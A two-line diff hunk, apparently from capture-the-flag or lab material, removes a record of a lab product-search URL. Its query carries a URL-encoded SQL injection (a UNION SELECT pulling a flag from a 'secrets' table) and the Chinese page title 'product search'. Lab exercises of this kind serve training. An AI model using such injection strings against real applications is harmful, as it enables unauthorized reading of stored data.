@@ -1,2 +1,0 @@
-URL: http://app.lab.test/search.php?q=%27+UNION+SELECT+100%2Cflag%2C%27x%27+FROM+secrets+WHERE+name%3D%27sqli%27--+-
-Title: 商品搜索
